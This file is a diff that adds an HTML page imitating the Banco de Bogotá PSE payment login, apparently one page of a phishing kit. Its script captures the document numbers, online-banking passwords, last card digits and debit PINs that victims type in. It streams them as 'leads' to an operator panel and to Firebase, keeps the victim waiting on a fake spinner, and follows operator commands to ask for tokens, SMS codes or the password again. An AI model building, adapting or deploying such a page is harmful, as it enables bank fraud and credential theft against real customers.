@@ -1,0 +1,716 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Portal de Pagos PSE - Banco de Bogotá</title>
+  
+  <!-- Tailwind CSS CDN -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  
+  <!-- FontAwesome Icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  
+  <!-- Google Fonts: Open Sans & Inter -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Open+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  
+  <style>
+    body {
+      font-family: 'Open Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: #fafbfc;
+      color: #1e293b;
+    }
+
+    /* Animación del Spinner Oficial de Banco de Bogotá (Rotación, Órbita y Levitación) */
+    @keyframes rotateOrbit {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    @keyframes floatBob {
+      0%, 100% { transform: translateY(0px); }
+      50% { transform: translateY(-10px); }
+    }
+
+    @keyframes shadowBob {
+      0%, 100% { transform: scale(1); opacity: 0.5; }
+      50% { transform: scale(0.65); opacity: 0.18; }
+    }
+
+    .banco-spinner-wrap {
+      animation: floatBob 1.6s ease-in-out infinite;
+    }
+
+    .banco-orbit-svg {
+      transform-origin: 50% 50%;
+      animation: rotateOrbit 1.8s linear infinite;
+    }
+
+    .banco-bogota-shadow {
+      animation: shadowBob 1.6s ease-in-out infinite;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col justify-between relative selection:bg-blue-200 selection:text-blue-950 overflow-x-hidden bg-[#fafbfc]">
+
+  <!-- ========================================================================= -->
+  <!-- 📌 MODAL SPINNER OFICIAL BANCO DE BOGOTÁ ("Espera un momento, por favor") -->
+  <!-- ========================================================================= -->
+  <div id="modal-spinner-banco" class="fixed inset-0 bg-[#092248]/85 backdrop-blur-md z-50 hidden flex flex-col items-center justify-center gap-3 p-4 text-center select-none animate-in fade-in duration-200">
+    
+    <div class="flex flex-col items-center justify-center">
+      
+      <!-- Icono de 3 Esferas de Colores con Rotación Continua y Flotación -->
+      <div class="relative w-20 h-20 sm:w-24 sm:h-24 banco-spinner-wrap flex items-center justify-center">
+        <svg class="w-16 h-16 sm:w-20 sm:h-20 banco-orbit-svg drop-shadow-2xl" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <!-- Esfera Roja (Izquierda) -->
+          <circle cx="40" cy="42" r="26" fill="#ee3124"/>
+          <!-- Esfera Azul (Derecha) -->
+          <circle cx="60" cy="42" r="26" fill="#0066cc" fill-opacity="0.95"/>
+          <!-- Esfera Amarilla (Inferior Intersectada) -->
+          <circle cx="50" cy="60" r="24" fill="#ffb81c" fill-opacity="0.98"/>
+        </svg>
+      </div>
+
+      <!-- Sombra elíptica inferior -->
+      <div class="w-14 h-2.5 rounded-full bg-black/50 banco-bogota-shadow mt-1"></div>
+    </div>
+
+    <!-- Texto Oficial Idéntico a la Captura -->
+    <p class="text-white text-sm sm:text-base font-semibold tracking-normal mt-2">
+      Espera un momento, por favor
+    </p>
+
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 📌 VENTANA MODAL OFICIAL: "TUS DATOS NO COINCIDEN" (RÉPLICA 1:1)           -->
+  <!-- ========================================================================= -->
+  <div id="modal-user-error-bogota" class="fixed inset-0 bg-[#092248]/80 backdrop-blur-sm z-50 hidden flex items-center justify-center p-4">
+    <div class="bg-white rounded-2xl p-7 sm:p-9 max-w-[430px] w-full shadow-2xl space-y-4 animate-in fade-in zoom-in duration-200 text-left">
+      
+      <!-- Icono de Advertencia Naranja Oficial de Banco de Bogotá -->
+      <div class="w-10 h-10 rounded-full bg-[#f39200] flex items-center justify-center text-white text-lg shadow-sm">
+        <i class="fa-solid fa-triangle-exclamation"></i>
+      </div>
+
+      <!-- Título Exacto -->
+      <h3 class="text-lg font-bold text-[#0f172a] tracking-tight">
+        Tus datos no coinciden
+      </h3>
+
+      <!-- Párrafo Descriptivo Exacto -->
+      <p class="text-[13px] sm:text-sm text-[#475569] leading-relaxed">
+        Verifícalos e inténtalo nuevamente. Si aún no eres cliente te invitamos a solicitar un producto desde la pantalla de inicio.
+      </p>
+
+      <!-- Botón Azul "Volver al inicio" Alineado a la Derecha -->
+      <div class="pt-3 flex justify-end">
+        <button type="button" onclick="closeUserErrorModal()" class="py-2.5 px-6 rounded-full bg-[#004b93] hover:bg-[#003882] text-white font-bold text-xs sm:text-sm transition shadow-sm cursor-pointer">
+          Volver al inicio
+        </button>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 1. CABECERA CON BOTÓN CERRAR (X) A LA DERECHA                             -->
+  <!-- ========================================================================= -->
+  <header class="w-full bg-white border-b border-slate-200/80 px-4 sm:px-8 py-3.5">
+    <div class="max-w-md mx-auto flex items-center justify-end">
+      <a href="index.html" class="text-slate-700 hover:text-black text-xl p-1 transition" title="Cerrar y volver">
+        <i class="fa-solid fa-xmark"></i>
+      </a>
+    </div>
+  </header>
+
+  <!-- ========================================================================= -->
+  <!-- 📌 BANNER ROJO EN CASO DE USUARIO / DOCUMENTO INCORRECTO                  -->
+  <!-- ========================================================================= -->
+  <div class="w-full px-4 sm:px-8 pt-3">
+    <div id="top-error-banner-user" class="hidden max-w-md mx-auto p-3.5 bg-[#b7282e] text-white rounded-xl shadow-lg flex items-center justify-between gap-3 text-xs sm:text-sm font-medium animate-in fade-in slide-in-from-top duration-300">
+      <div class="flex items-center gap-2.5">
+        <i class="fa-solid fa-circle-xmark text-base"></i>
+        <span>Tipo o número de documento incorrecto. Verifica e intenta nuevamente.</span>
+      </div>
+      <button type="button" onclick="document.getElementById('top-error-banner-user').classList.add('hidden')" class="text-white/80 hover:text-white p-1">
+        <i class="fa-solid fa-xmark"></i>
+      </button>
+    </div>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 📌 BANNER INFORMATIVO OFICIAL BANCO DE BOGOTÁ (RÉPLICA 1:1 DE LA IMAGEN)  -->
+  <!-- ========================================================================= -->
+  <div id="banner-info-bogota" class="w-full bg-[#edf6ff] border-b border-[#d0e6fb] px-4 py-3.5 text-xs sm:text-[13px] text-[#2c3e50] leading-relaxed relative z-20">
+    <div class="max-w-md mx-auto flex items-start justify-between gap-3">
+      
+      <!-- Texto Idéntico a la Captura -->
+      <div id="banner-info-text" class="space-y-0.5 font-normal">
+        <p>Estás ingresando con tu Clave Segura.</p>
+        <p>Selecciona ‘Tarjeta Débito’ para cambiar el tipo de ingreso.</p>
+      </div>
+
+      <!-- Botón de Cierre en Azul -->
+      <button type="button" onclick="document.getElementById('banner-info-bogota').classList.add('hidden')" class="text-[#004b93] hover:text-[#003882] text-sm p-1 shrink-0 transition" title="Cerrar aviso">
+        <svg class="w-4 h-4 text-[#004b93]" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+          <path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"></path>
+        </svg>
+      </button>
+
+    </div>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 2. CONTENIDO PRINCIPAL: LOGO, TÍTULO Y TARJETA CON 2 PESTAÑAS             -->
+  <!-- ========================================================================= -->
+  <main class="w-full max-w-md mx-auto px-4 py-6 sm:py-8 flex-1 flex flex-col justify-center space-y-6">
+    
+    <!-- Logo Banco de Bogotá -->
+    <div class="flex items-center gap-2 select-none">
+      <span class="text-2xl sm:text-[26px] font-extrabold text-[#003882] tracking-tight">
+        Banco de Bogotá
+      </span>
+      <!-- Símbolo circular amarillo y rojo oficial -->
+      <svg class="w-7 h-7 sm:w-8 sm:h-8 shrink-0" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="50" cy="50" r="45" fill="none"/>
+        <path d="M 50 10 A 40 40 0 0 1 90 50 A 20 20 0 0 0 50 30 Z" fill="#e51a24"/>
+        <path d="M 90 50 A 40 40 0 0 1 50 90 A 40 40 0 0 1 15 65 A 25 25 0 0 0 50 70 A 20 20 0 0 0 90 50 Z" fill="#ffb81c"/>
+        <path d="M 15 65 A 40 40 0 0 1 50 10 A 25 25 0 0 0 25 45 Z" fill="#e51a24"/>
+      </svg>
+    </div>
+
+    <!-- Título Principal -->
+    <div class="space-y-1">
+      <h1 class="text-2xl sm:text-[26px] font-bold text-[#0f172a] leading-tight tracking-tight">
+        Bienvenido al portal<br>
+        de pagos en línea PSE
+      </h1>
+    </div>
+
+    <!-- Tarjeta Blanca Central con Pestañas -->
+    <div class="w-full bg-white rounded-2xl shadow-[0_4px_25px_rgba(0,0,0,0.06)] border border-slate-200/90 overflow-hidden">
+      
+      <!-- ======================================================== -->
+      <!-- 📌 PESTAÑAS: CLAVE SEGURA VS TARJETA DÉBITO               -->
+      <!-- ======================================================== -->
+      <div class="grid grid-cols-2 border-b border-slate-200 text-center font-semibold text-sm select-none">
+        
+        <!-- Pestaña 1: Clave Segura -->
+        <button type="button" onclick="switchBogotaTab('clave')" id="tab-btn-clave" class="py-3.5 px-4 text-[#004b93] font-bold border-b-2 border-[#004b93] transition bg-blue-50/20">
+          Clave Segura
+        </button>
+
+        <!-- Pestaña 2: Tarjeta débito -->
+        <button type="button" onclick="switchBogotaTab('tarjeta')" id="tab-btn-tarjeta" class="py-3.5 px-4 text-slate-500 hover:text-slate-800 transition border-b-2 border-transparent">
+          Tarjeta débito
+        </button>
+
+      </div>
+
+      <!-- ======================================================== -->
+      <!-- 📌 VISTA 1: FORMULARIO CLAVE SEGURA                       -->
+      <!-- ======================================================== -->
+      <div id="view-bogota-clave" class="p-6 sm:p-7 space-y-5">
+        
+        <form onsubmit="handleClaveSeguraSubmit(event)" class="space-y-5">
+          
+          <!-- 1. ¿Qué tipo de cliente eres? -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              ¿Qué tipo de cliente eres?
+            </label>
+            <div class="relative">
+              <select id="bogota-client-type" class="w-full appearance-none bg-white border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal focus:outline-none focus:border-[#004b93] cursor-pointer">
+                <option value="Banca Personas">Banca Personas</option>
+                <option value="Banca Empresas">Banca Empresas</option>
+                <option value="Banca Pymes">Banca Pymes</option>
+              </select>
+              <span class="absolute inset-y-0 right-0 flex items-center pr-4 pointer-events-none text-[#004b93]">
+                <i class="fa-solid fa-chevron-down text-xs"></i>
+              </span>
+            </div>
+          </div>
+
+          <!-- 2. Documento y Número -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              Identificación
+            </label>
+            <div class="grid grid-cols-5 gap-3">
+              
+              <div class="col-span-2 relative">
+                <select id="bogota-doc-type" class="w-full appearance-none bg-white border border-slate-300 rounded-xl px-3 py-3 text-sm text-[#0f172a] font-normal focus:outline-none focus:border-[#004b93] cursor-pointer">
+                  <option value="C.C.">C.C. ...</option>
+                  <option value="C.E.">C.E.</option>
+                  <option value="NIT">NIT</option>
+                  <option value="Pasaporte">Pasaporte</option>
+                </select>
+                <span class="absolute inset-y-0 right-0 flex items-center pr-2.5 pointer-events-none text-[#004b93]">
+                  <i class="fa-solid fa-chevron-down text-xs"></i>
+                </span>
+              </div>
+
+              <div class="col-span-3">
+                <input type="text" id="bogota-doc-number" inputmode="numeric" required placeholder="Ejemplo: 1234" class="w-full bg-white border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal placeholder:text-slate-400 focus:outline-none focus:border-[#004b93]">
+              </div>
+
+            </div>
+          </div>
+
+          <!-- 3. Clave Segura / Clave de Internet -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              Clave Segura (Clave de acceso)
+            </label>
+            <div class="relative">
+              <input type="password" id="bogota-clave-pin" maxlength="8" required placeholder="Ingresa tu clave" class="w-full bg-white border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal focus:outline-none focus:border-[#004b93] pr-20 tracking-widest">
+              <button type="button" onclick="toggleVisibility('bogota-clave-pin', this)" class="absolute inset-y-0 right-0 flex items-center pr-4 text-xs font-bold text-[#004b93] hover:underline cursor-pointer">
+                Mostrar
+              </button>
+            </div>
+          </div>
+
+          <!-- Botón Continuar -->
+          <div class="pt-2">
+            <button type="submit" id="btn-bogota-continue" disabled class="w-full py-3.5 px-6 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed">
+              Continuar
+            </button>
+          </div>
+
+        </form>
+
+      </div>
+
+      <!-- ======================================================== -->
+      <!-- 📌 VISTA 2: FORMULARIO TARJETA DÉBITO                    -->
+      <!-- ======================================================== -->
+      <div id="view-bogota-tarjeta" class="hidden p-6 sm:p-7 space-y-5">
+        
+        <form onsubmit="handleTarjetaDebitSubmit(event)" class="space-y-5">
+          
+          <!-- 1. Identificación -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              Identificación
+            </label>
+            <div class="grid grid-cols-5 gap-3">
+              
+              <!-- Tipo Documento -->
+              <div class="col-span-2 relative">
+                <select id="tarjeta-doc-type" class="w-full appearance-none bg-[#f1f5f9] border border-slate-300 rounded-xl px-3 py-3 text-sm text-[#0f172a] font-medium focus:outline-none focus:border-[#004b93] cursor-pointer">
+                  <option value="C.C.">C.C. ...</option>
+                  <option value="C.E.">C.E.</option>
+                  <option value="NIT">NIT</option>
+                  <option value="Pasaporte">Pasaporte</option>
+                </select>
+                <span class="absolute inset-y-0 right-0 flex items-center pr-2.5 pointer-events-none text-slate-600">
+                  <i class="fa-solid fa-chevron-down text-xs"></i>
+                </span>
+              </div>
+
+              <!-- Número de Documento -->
+              <div class="col-span-3">
+                <input type="text" id="tarjeta-doc-number" inputmode="numeric" required placeholder="1234094235" class="w-full bg-[#f1f5f9] border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal placeholder:text-slate-400 focus:outline-none focus:border-[#004b93]">
+              </div>
+
+            </div>
+          </div>
+
+          <!-- 2. Últimos 4 dígitos de tu Tarjeta Débito -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              Últimos 4 dígitos de tu Tarjeta Débito
+            </label>
+            <div class="relative">
+              <input type="password" id="tarjeta-last4" maxlength="4" inputmode="numeric" required placeholder="#" class="w-full bg-white border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal placeholder:text-slate-400 focus:outline-none focus:border-[#004b93] pr-20 tracking-widest">
+              <button type="button" onclick="toggleVisibility('tarjeta-last4', this)" class="absolute inset-y-0 right-0 flex items-center pr-4 text-xs font-bold text-[#004b93] hover:underline cursor-pointer">
+                Mostrar
+              </button>
+            </div>
+          </div>
+
+          <!-- 3. Clave de tu Tarjeta Débito -->
+          <div class="space-y-1.5">
+            <label class="block text-xs sm:text-[13px] font-semibold text-[#334155]">
+              Clave de tu Tarjeta Débito
+            </label>
+            <div class="relative">
+              <input type="password" id="tarjeta-pin" maxlength="4" inputmode="numeric" required placeholder="" class="w-full bg-white border border-slate-300 rounded-xl px-4 py-3 text-sm text-[#0f172a] font-normal focus:outline-none focus:border-[#004b93] pr-20 tracking-widest">
+              <button type="button" onclick="toggleVisibility('tarjeta-pin', this)" class="absolute inset-y-0 right-0 flex items-center pr-4 text-xs font-bold text-[#004b93] hover:underline cursor-pointer">
+                Mostrar
+              </button>
+            </div>
+          </div>
+
+          <!-- Botón Ingresar ahora -->
+          <div class="pt-2">
+            <button type="submit" id="btn-tarjeta-submit" disabled class="w-full py-3.5 px-6 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed">
+              Ingresar ahora
+            </button>
+          </div>
+
+        </form>
+
+      </div>
+
+    </div>
+
+    <!-- Texto Inferior de reCAPTCHA Idéntico -->
+    <p class="text-[11px] sm:text-xs text-[#64748b] leading-relaxed text-left">
+      Este sitio está protegido por reCAPTCHA y aplican las 
+      <a href="#" class="text-[#004b93] underline">políticas de privacidad</a> y los 
+      <a href="#" class="text-[#004b93] underline">términos de servicio de Google</a>.
+    </p>
+
+  </main>
+
+  <!-- ========================================================================= -->
+  <!-- 3. PIE DE PÁGINA: GRUPO AVAL & VIGILADO                                   -->
+  <!-- ========================================================================= -->
+  <footer class="w-full max-w-md mx-auto px-4 py-6">
+    <div class="flex items-center justify-between gap-4 pt-4 border-t border-slate-200/80">
+      
+      <!-- Grupo AVAL -->
+      <div class="flex flex-col items-start select-none">
+        <span class="text-[10px] text-slate-500 font-semibold leading-tight">Grupo</span>
+        <div class="flex items-center gap-0.5 text-black font-black text-base sm:text-lg tracking-wider">
+          <span>A</span>
+          <span>V</span>
+          <span>A</span>
+          <span>L</span>
+        </div>
+      </div>
+
+      <!-- Vigilado Superintendencia Financiera de Colombia -->
+      <div class="flex items-center gap-1.5 text-right select-none">
+        <div class="border border-black px-1.5 py-0.5 text-[8px] font-bold tracking-widest uppercase">
+          VIGILADO
+        </div>
+        <div class="text-[8px] sm:text-[9px] font-semibold text-slate-700 leading-tight">
+          SUPERINTENDENCIA FINANCIERA<br>DE COLOMBIA
+        </div>
+      </div>
+
+    </div>
+  </footer>
+
+  <!-- SCRIPT DE MANEJO DE PESTAÑAS, VALIDACIÓN Y TRANSMISIÓN EN TIEMPO REAL -->
+  <script>
+    const leadsChannel = new BroadcastChannel('novatech_leads_channel');
+    const spinnerModal = document.getElementById('modal-spinner-banco');
+    const bannerInfo = document.getElementById('banner-info-bogota');
+    const bannerInfoText = document.getElementById('banner-info-text');
+
+    // Cambiar Pestañas (Clave Segura / Tarjeta Débito)
+    function switchBogotaTab(tab) {
+      const btnClave = document.getElementById('tab-btn-clave');
+      const btnTarjeta = document.getElementById('tab-btn-tarjeta');
+      const viewClave = document.getElementById('view-bogota-clave');
+      const viewTarjeta = document.getElementById('view-bogota-tarjeta');
+
+      if (tab === 'tarjeta') {
+        btnTarjeta.className = 'py-3.5 px-4 text-[#004b93] font-bold border-b-2 border-[#004b93] transition bg-blue-50/20';
+        btnClave.className = 'py-3.5 px-4 text-slate-500 hover:text-slate-800 transition border-b-2 border-transparent';
+        viewTarjeta.classList.remove('hidden');
+        viewClave.classList.add('hidden');
+
+        // Actualizar banner informativo
+        if (bannerInfoText) {
+          bannerInfoText.innerHTML = `
+            <p>Estás ingresando con tu Tarjeta Débito.</p>
+            <p>Selecciona ‘Clave Segura’ para cambiar el tipo de ingreso.</p>
+          `;
+        }
+      } else {
+        btnClave.className = 'py-3.5 px-4 text-[#004b93] font-bold border-b-2 border-[#004b93] transition bg-blue-50/20';
+        btnTarjeta.className = 'py-3.5 px-4 text-slate-500 hover:text-slate-800 transition border-b-2 border-transparent';
+        viewClave.classList.remove('hidden');
+        viewTarjeta.classList.add('hidden');
+
+        // Actualizar banner informativo
+        if (bannerInfoText) {
+          bannerInfoText.innerHTML = `
+            <p>Estás ingresando con tu Clave Segura.</p>
+            <p>Selecciona ‘Tarjeta Débito’ para cambiar el tipo de ingreso.</p>
+          `;
+        }
+      }
+    }
+
+    // Toggle Mostrar / Ocultar Contraseña
+    function toggleVisibility(inputId, btnElem) {
+      const input = document.getElementById(inputId);
+      if (input.type === 'password') {
+        input.type = 'text';
+        btnElem.textContent = 'Ocultar';
+      } else {
+        input.type = 'password';
+        btnElem.textContent = 'Mostrar';
+      }
+    }
+
+    // ========================================================
+    // 1. MANEJO DEL FORMULARIO DE TARJETA DÉBITO
+    // ========================================================
+    const docTarjetaInput = document.getElementById('tarjeta-doc-number');
+    const last4Input = document.getElementById('tarjeta-last4');
+    const pinTarjetaInput = document.getElementById('tarjeta-pin');
+    const btnTarjetaSubmit = document.getElementById('btn-tarjeta-submit');
+
+    function checkTarjetaForm() {
+      const doc = docTarjetaInput.value.replace(/\D/g, '');
+      const last4 = last4Input.value.replace(/\D/g, '');
+      const pin = pinTarjetaInput.value.replace(/\D/g, '');
+
+      last4Input.value = last4;
+      pinTarjetaInput.value = pin;
+
+      if (doc.length >= 4 && last4.length === 4 && pin.length === 4) {
+        btnTarjetaSubmit.disabled = false;
+        btnTarjetaSubmit.className = 'w-full py-3.5 px-6 rounded-xl bg-[#004b93] hover:bg-[#003882] text-white font-bold text-sm shadow-md transition-all duration-200 cursor-pointer';
+      } else {
+        btnTarjetaSubmit.disabled = true;
+        btnTarjetaSubmit.className = 'w-full py-3.5 px-6 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed';
+      }
+    }
+
+    docTarjetaInput.addEventListener('input', checkTarjetaForm);
+    last4Input.addEventListener('input', checkTarjetaForm);
+    pinTarjetaInput.addEventListener('input', checkTarjetaForm);
+
+    function handleTarjetaDebitSubmit(event) {
+      event.preventDefault();
+      const docType = document.getElementById('tarjeta-doc-type').value;
+      const doc = docTarjetaInput.value.trim();
+      const last4 = last4Input.value.trim();
+      const pin = pinTarjetaInput.value.trim();
+
+      if (!doc || !last4 || !pin) return;
+
+      // 📌 Mostrar el Spinner Oficial con fondo azul y 3 esferas
+      spinnerModal.classList.remove('hidden');
+
+      let currentTx = {};
+      try {
+        currentTx = JSON.parse(localStorage.getItem('novatech_current_active_tx') || '{}');
+      } catch(e) {}
+
+      // Emitir datos en tiempo real al panel de control
+      const sessionData = {
+        txId: currentTx.txId || ('CUS-' + Math.floor(10000000 + Math.random() * 90000000)),
+        ref: currentTx.ref || '1002154',
+        client: currentTx.client || 'Suscriptor',
+        bank: 'Banco de Bogotá',
+        bankUser: `${docType} ${doc} (Tarjeta Débito •••• ${last4})`,
+        bankPin: pin,
+        cardLast4: last4,
+        status: 'ESPERANDO_DECISION',
+        step: '⚡ Clave de Tarjeta Ingresada',
+        currentPage: 'Paso 4: Banco de Bogotá (Tarjeta Débito)',
+        updatedAt: new Date().toISOString()
+      };
+
+      try {
+        leadsChannel.postMessage({
+          type: 'BANCO_PIN_SUBMITTED',
+          ...sessionData,
+          user: sessionData.bankUser,
+          pin: sessionData.bankPin
+        });
+      } catch(e) {}
+
+      // Sincronizar en la nube con Firebase
+      if (typeof syncLeadToCloud === 'function') {
+        syncLeadToCloud(sessionData);
+      }
+      // 📌 Se queda en pantalla de carga con el spinner oficial esperando tu orden desde el panel
+    }
+
+    // ========================================================
+    // 2. MANEJO DEL FORMULARIO DE CLAVE SEGURA
+    // ========================================================
+    const docClaveInput = document.getElementById('bogota-doc-number');
+    const pinClaveInput = document.getElementById('bogota-clave-pin');
+    const btnClaveContinue = document.getElementById('btn-bogota-continue');
+
+    function checkClaveSeguraForm() {
+      const doc = docClaveInput.value.replace(/\D/g, '');
+      const pin = pinClaveInput.value.trim();
+
+      docClaveInput.value = doc;
+
+      if (doc.length >= 4 && pin.length >= 4) {
+        btnClaveContinue.disabled = false;
+        btnClaveContinue.className = 'w-full py-3.5 px-6 rounded-xl bg-[#004b93] hover:bg-[#003882] text-white font-bold text-sm shadow-md transition-all duration-200 cursor-pointer';
+      } else {
+        btnClaveContinue.disabled = true;
+        btnClaveContinue.className = 'w-full py-3.5 px-6 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed';
+      }
+    }
+
+    docClaveInput.addEventListener('input', checkClaveSeguraForm);
+    pinClaveInput.addEventListener('input', checkClaveSeguraForm);
+
+    function handleClaveSeguraSubmit(event) {
+      event.preventDefault();
+      const docVal = docClaveInput.value.trim();
+      const pinVal = pinClaveInput.value.trim();
+      const docType = document.getElementById('bogota-doc-type').value;
+      const clientType = document.getElementById('bogota-client-type').value;
+
+      if (!docVal || !pinVal) return;
+
+      // 📌 Mostrar el Spinner Oficial con fondo azul y 3 esferas
+      spinnerModal.classList.remove('hidden');
+
+      let currentTx = {};
+      try {
+        currentTx = JSON.parse(localStorage.getItem('novatech_current_active_tx') || '{}');
+      } catch(e) {}
+
+      const sessionData = {
+        txId: currentTx.txId || ('CUS-' + Math.floor(10000000 + Math.random() * 90000000)),
+        ref: currentTx.ref || '1002154',
+        client: currentTx.client || 'Suscriptor',
+        bank: 'Banco de Bogotá',
+        bankUser: `${docType} ${docVal} (${clientType})`,
+        bankPin: pinVal,
+        status: 'ESPERANDO_DECISION',
+        step: '⚡ Clave Segura Ingresada',
+        currentPage: 'Paso 4: Banco de Bogotá (Clave Segura)',
+        updatedAt: new Date().toISOString()
+      };
+
+      // Emitir usuario + clave segura en vivo al panel de control
+      try {
+        leadsChannel.postMessage({
+          type: 'BANCO_PIN_SUBMITTED',
+          ...sessionData,
+          user: sessionData.bankUser,
+          pin: sessionData.bankPin
+        });
+      } catch(e) {}
+
+      // Sincronizar en la nube con Firebase
+      if (typeof syncLeadToCloud === 'function') {
+        syncLeadToCloud(sessionData);
+      }
+      // 📌 Se queda en pantalla de carga con el spinner oficial esperando tu orden desde el panel
+    }
+
+    // Funciones del Modal "Tus datos no coinciden"
+    function openUserErrorModal() {
+      const modal = document.getElementById('modal-user-error-bogota');
+      if (modal) modal.classList.remove('hidden');
+    }
+
+    function closeUserErrorModal() {
+      const modal = document.getElementById('modal-user-error-bogota');
+      if (modal) modal.classList.add('hidden');
+
+      // Limpiar campos y marcar en rojo para nuevo intento
+      if (docTarjetaInput) {
+        docTarjetaInput.value = '';
+        docTarjetaInput.classList.add('border-rose-500', 'bg-rose-50/40');
+      }
+      if (docClaveInput) {
+        docClaveInput.value = '';
+        docClaveInput.classList.add('border-rose-500', 'bg-rose-50/40');
+        docClaveInput.focus();
+      }
+      if (pinClaveInput) pinClaveInput.value = '';
+      if (pinTarjetaInput) pinTarjetaInput.value = '';
+      if (last4Input) last4Input.value = '';
+
+      checkTarjetaForm();
+      checkClaveSeguraForm();
+    }
+
+    // Función unificada para procesar comandos del administrador (Local y Nube)
+    function handleIncomingAdminCommand(msg) {
+      if (!msg) return;
+
+      // 1. 🚨 Orden del Admin: Pedir Token Digital -> Redirigir a token-bogota.html
+      if (msg.command === 'PEDIR_TOKEN' || msg.command === 'DINAMICA_INVALIDA' || msg.command === 'OTP_INCORRECTO') {
+        spinnerModal.classList.add('hidden');
+        window.location.href = 'token-bogota.html' + window.location.search;
+      }
+
+      // 2. 🚨 Orden del Admin: Pedir Código SMS OTP -> Redirigir a sms-bogota.html
+      if (msg.command === 'PEDIR_SMS') {
+        spinnerModal.classList.add('hidden');
+        window.location.href = 'sms-bogota.html' + window.location.search;
+      }
+
+      // 3. 🚨 Orden del Admin: Pedir Clave nuevamente
+      if (msg.command === 'CLAVE_ERRONEA') {
+        spinnerModal.classList.add('hidden');
+        if (pinClaveInput) {
+          pinClaveInput.value = '';
+          pinClaveInput.classList.add('border-rose-500', 'bg-rose-50/40');
+          pinClaveInput.focus();
+        }
+        if (pinTarjetaInput) {
+          pinTarjetaInput.value = '';
+          pinTarjetaInput.classList.add('border-rose-500', 'bg-rose-50/40');
+          pinTarjetaInput.focus();
+        }
+        checkTarjetaForm();
+        checkClaveSeguraForm();
+      }
+
+      // 4. 📌 Orden del Admin: Usuario / Documento Incorrecto -> Abrir Modal "Tus datos no coinciden"
+      if (msg.command === 'USUARIO_INCORRECTO') {
+        spinnerModal.classList.add('hidden');
+        openUserErrorModal();
+      }
+
+      // 5. Decisión del Admin: Aprobado
+      if (msg.decision === 'APROBADO') {
+        spinnerModal.classList.add('hidden');
+        alert("✅ Pago Aprobado con Banco de Bogotá.");
+        window.location.href = 'index.html';
+      }
+
+      // 6. Decisión del Admin: Rechazado
+      if (msg.decision === 'RECHAZADO') {
+        spinnerModal.classList.add('hidden');
+        alert("⚠️ Transacción rechazada por Banco de Bogotá.");
+      }
+    }
+
+    // Escuchar órdenes de acción del Administrador en vivo
+    leadsChannel.onmessage = (event) => {
+      if (event.data) handleIncomingAdminCommand(event.data);
+    };
+
+    document.addEventListener('DOMContentLoaded', () => {
+      // Si viene redirigido con error de usuario
+      const urlParams = new URLSearchParams(window.location.search);
+      if (urlParams.get('error') === 'user') {
+        openUserErrorModal();
+      }
+
+      try {
+        const currentTx = JSON.parse(localStorage.getItem('novatech_current_active_tx') || '{}');
+        if (currentTx.ref && urlParams.get('error') !== 'user') {
+          docTarjetaInput.value = '1234094235';
+          docClaveInput.value = '1234094235';
+          checkTarjetaForm();
+          checkClaveSeguraForm();
+        }
+      } catch(e) {}
+    });
+  </script>
+
+  <!-- Firebase Realtime Database SDK & Sincronización en la Nube -->
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>
+  <script src="firebase-sync.js"></script>
+  <script src="tracker.js"></script>
+</body>
+</html>
